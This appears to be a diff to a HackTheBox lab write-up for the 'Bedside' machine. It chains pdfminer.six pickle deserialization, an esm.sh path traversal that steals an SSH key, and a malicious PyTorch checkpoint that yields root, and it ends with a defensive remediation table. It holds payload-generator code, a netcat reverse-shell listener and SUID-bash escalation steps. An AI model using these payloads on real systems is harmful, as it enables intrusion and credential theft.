@@ -12,9 +12,12 @@ tags: ["htb", "linux", "vhost", "deserialization", "pdfminer", "pytorch", "lfi"]
 
 ## 1. Introduction
 
-**Bedside** is an advanced multi-stage Linux machine chaining **three modern deserialization and path-traversal vulnerabilities**: an upload parser bug inside a Docker container, a localhost web-bundler traversal leaking an SSH key, and a shared-volume PyTorch model checkpoint loaded by a `sudo`-permitted script as `root`.
+**Bedside** is a multi-stage Linux machine chaining **three modern deserialization and path-traversal vulnerabilities**: an upload parser bug inside a Docker container, a localhost web-bundler traversal leaking an SSH key, and a shared-volume PyTorch model checkpoint loaded by a `sudo`-permitted script as `root`.
 
-This box is a textbook example of why **chained trust boundaries** matter: no single misconfiguration hands over root, but each flaw dismantles the assumption protecting the next layer.
+Each stage illustrates a broken **trust boundary**:
+1. The upload portal trusts a PDF's embedded font encoding reference to resolve a local gzipped pickle file.
+2. The internal `esm.sh` bundler trusts normalized request paths without locking reads to its package root.
+3. The host training script trusts a model checkpoint written to a bind-mounted directory shared with the container.
 
 ---
 
@@ -56,6 +59,10 @@ sudo nmap -sC -sV -p- --min-rate 1500 <TARGET_IP> -oA nmap/bedside
 
 Results show ports **`22` (SSH)** and **`80` (Apache)** open, with **`3000`** filtered externally.
 
+### Why Virtual Host Fuzzing Matters
+
+Name-based virtual hosting routes multiple web applications behind a single IP address and port (`80`/`443`) based solely on the HTTP **`Host`** header. DNS subdomain enumeration does not discover private or unindexed virtual hosts on lab targets; fuzzing the `Host` header directly against Apache reveals them.
+
 Add `bedside.htb` to `/etc/hosts` and fuzz virtual hosts with `ffuf`:
 
 ```bash
@@ -65,6 +72,12 @@ ffuf -u http://bedside.htb/ -H "Host: FUZZ.bedside.htb" \
   -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
   -fs <BASELINE_SIZE> -t 40
 ```
+
+| Flag | Purpose |
+|---|---|
+| `-H "Host: FUZZ.bedside.htb"` | Inject wordlist entries into the HTTP `Host` header |
+| `-fs <BASELINE_SIZE>` | Filter out the default virtual host's response byte size |
+| `-t 40` | Run 40 concurrent HTTP workers |
 
 This reveals **`research.bedside.htb`**. Add it to `/etc/hosts` and inspect the site—it presents a medical-imaging upload portal noting that the following formats are accepted:
 
@@ -76,13 +89,17 @@ jpeg, jpg, png, bmp, tiff, dcm, pdf, archives
 
 ## 4. Initial Foothold: `pdfminer.six` Deserialization (`CVE-2025-64512`)
 
-Testing invalid uploads reveals an error message disclosing the **server's absolute upload path**. Because the backend parses uploaded PDFs using a vulnerable version of **`pdfminer.six`**, it is susceptible to **`CVE-2025-64512`**:
+### Internal Mechanism
 
-1. `pdfminer.six` loads custom font **`/Encoding` (CMap)** entries from files referenced inside a PDF by calling Python's unsafe **`pickle.load()`** on gzipped `.pickle.gz` files.
-2. Upload a crafted **`.pickle.gz`** payload containing a `__reduce__` reverse shell trigger.
-3. Upload a crafted **PDF** whose font `/Encoding` CMap references the uploaded `.pickle.gz` path disclosed earlier.
+Python's `pickle` module is a stack-based virtual machine, **not** a passive data serialization format. During `pickle.load()`, opcodes such as `REDUCE` (`R`) invoke arbitrary callables returned by an object's `__reduce__()` method.
 
-Example payload generator:
+In vulnerable versions of **`pdfminer.six`**, `CMapDB._load_data()` resolves custom font **`/Encoding` (CMap)** names extracted from a PDF directly against the filesystem, appends `.pickle.gz`, decompresses the file, and passes it to **`pickle.load()`**. When an attacker can both (a) upload a `.pickle.gz` file to a known path and (b) upload a PDF referencing that path inside a font `/Encoding` dictionary, PDF parsing executes arbitrary code immediately.
+
+Testing invalid uploads reveals an error message disclosing the **server's absolute upload path**. This provides the exact target path needed by the CMap reference.
+
+### Generating and Delivering the Payload
+
+Create the malicious `.pickle.gz` payload:
 
 ```python
 import gzip, pickle, os
@@ -96,22 +113,34 @@ with gzip.open("evil.pickle.gz", "wb") as f:
     pickle.dump(Exploit(), f)
 ```
 
-Start a listener (`nc -lvnp 4444`), upload `evil.pickle.gz` followed by the referencing PDF, and catch the shell as **`datawrangler`** inside a Docker container.
+Start a listener (`nc -lvnp 4444`), upload `evil.pickle.gz` first (so it sits at the disclosed upload directory), then upload a crafted PDF whose font `/Encoding` CMap entry points to the uploaded `.pickle.gz` path (without the `.pickle.gz` suffix, depending on how `pdfminer.six` appends it).
+
+Catch the shell as **`datawrangler`** inside a Docker container and upgrade to a full PTY:
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+```
 
 ---
 
 ## 5. Pivoting Out of the Container (`CVE-2025-59341`)
 
-Enumerate internal network services inside the container:
+Enumerate internal network interfaces, routing, and listening sockets inside the container:
 
 ```bash
 ss -lntp
 ip addr
+cat /proc/mounts
 ```
 
-Port **`3000`** is running an internal service (an `esm.sh` instance) vulnerable to **path traversal / LFI (`CVE-2025-59341`)**. Leverage the traversal to read sensitive files—specifically the host/developer **SSH private key** (`/home/developer/.ssh/id_rsa`).
+Notice two key facts:
+- Port **`3000`** is running an internal service (an **`esm.sh`** instance) reachable from the container network.
+- A datastore volume is bind-mounted into the container (important for the final privilege escalation stage).
 
-Save the key locally, lock permissions, and authenticate as **`developer`**:
+The internal `esm.sh` instance is vulnerable to **path traversal / LFI (`CVE-2025-59341`)** where crafted relative path segments escape the expected package directory and read arbitrary files accessible to the server process. Leverage the traversal against port `3000` to read sensitive host files—specifically the developer **SSH private key** (`/home/developer/.ssh/id_rsa`).
+
+Save the key locally, restrict permissions (OpenSSH refuses keys readable by group/others), and authenticate as **`developer`**:
 
 ```bash
 chmod 600 developer_id_rsa
@@ -123,19 +152,19 @@ cat ~/user.txt
 
 ## 6. Privilege Escalation to `root`: PyTorch Checkpoint Deserialization (`CVE-2025-58756`)
 
-Check sudo permissions as `developer`:
+Check `sudo` permissions as `developer`:
 
 ```bash
 sudo -l
 ```
 
-`developer` is permitted to run a **MONAI / PyTorch model training Python script** as `root`. Reading the script reveals that it automatically picks up and loads the newest `.pt` checkpoint from a **shared writable datastore directory** using **`torch.load()`** without safe `weights_only=True` enforcement (affected by **`CVE-2025-58756`**).
+`developer` is permitted to run a **MONAI / PyTorch model training Python script** as `root`. Reading the script reveals that it automatically picks up and loads the newest `.pt` checkpoint from a **shared writable datastore directory** using **`torch.load()`** without enforcing `weights_only=True` (affected by **`CVE-2025-58756`**).
 
 ### Why `torch.load()` Equals Arbitrary Code Execution
 
-PyTorch `.pt` / `.pth` checkpoints are zip archives containing **Python pickle streams** by default. Unpickling an untrusted `.pt` file executes arbitrary Python code via `__reduce__` in the security context of the loading process—here, **`root`**.
+PyTorch `.pt` / `.pth` checkpoint files are standard ZIP archives containing metadata, tensor storage blobs, and a **Python pickle stream** (`data.pkl`). By default in legacy PyTorch configurations (`weights_only=False`), `torch.load()` unpickles `data.pkl` directly—executing any `__reduce__` callable inside the security context of the loading process (`root`). Even when a script performs no `eval()` or `os.system()` itself, calling `torch.load()` on an untrusted path hands over full code execution.
 
-Craft a malicious checkpoint with a newer timestamp inside the writable directory (either from your host or via the container user with write permissions):
+Craft a malicious checkpoint with a newer timestamp inside the writable shared directory (either directly as `developer` or via the container user with write permissions):
 
 ```python
 import torch, os
@@ -154,10 +183,26 @@ Run the permitted `sudo` training script as `developer`. When `torch.load()` des
 id && cat /root/root.txt
 ```
 
+- `-p`: preserve the effective UID (`euid=0`) when invoking a SUID-root `/bin/bash` binary (without `-p`, Bash drops privileges back to the real UID).
+
 ---
 
-## 7. Key Takeaways & Defensive Remediation
+## 7. Detection & Defensive Remediation
 
-1. **Never Unpickle Untrusted Data**: Both `pdfminer.six` (`.pickle.gz` CMap files) and PyTorch (`torch.load()`) suffered RCE through unsafe pickle deserialization. Always use `weights_only=True` in PyTorch (or **safetensors**) and keep parser libraries updated.
-2. **Avoid Detailed Path Disclosures**: Validation errors should never echo absolute server filesystem paths back to callers.
-3. **Treat Shared Container Volumes as Untrusted**: Any writable bind-mount shared with a host-side `root` process is a direct container-escape primitive.
+| Vulnerability | Defensive Control |
+|---|---|
+| `pdfminer.six` CMap `.pickle.gz` RCE (`CVE-2025-64512`) | Upgrade `pdfminer.six` to a patched release; isolate document parsers in sandboxed, read-only containers with no egress; strip untrusted extensions during upload |
+| Path disclosure in upload errors | Return generic validation errors to callers; log full filesystem paths strictly server-side |
+| `esm.sh` path traversal (`CVE-2025-59341`) | Patch `esm.sh`, canonicalize and validate resolved paths against an explicit root prefix, and isolate internal services with least-privilege users |
+| PyTorch `torch.load()` RCE (`CVE-2025-58756`) | Pass `weights_only=True` on every `torch.load()` call or migrate model weights to **`safetensors`**; never let a host `root` process load artifacts from a container-writable bind mount |
+
+---
+
+## 8. References
+
+- **Python Documentation** — `pickle` module security warning (*The pickle module is not secure*)
+- **PyTorch Documentation** — `torch.load()` and `weights_only=True` serialization security
+- **Hugging Face `safetensors`** — Safe tensor serialization format design
+- **MITRE ATT&CK T1190** — *Exploit Public-Facing Application*
+- **MITRE ATT&CK T1611** — *Escape to Host*
+- **MITRE ATT&CK T1548.001** — *Abuse Elevation Control Mechanism: Setuid and Setgid*
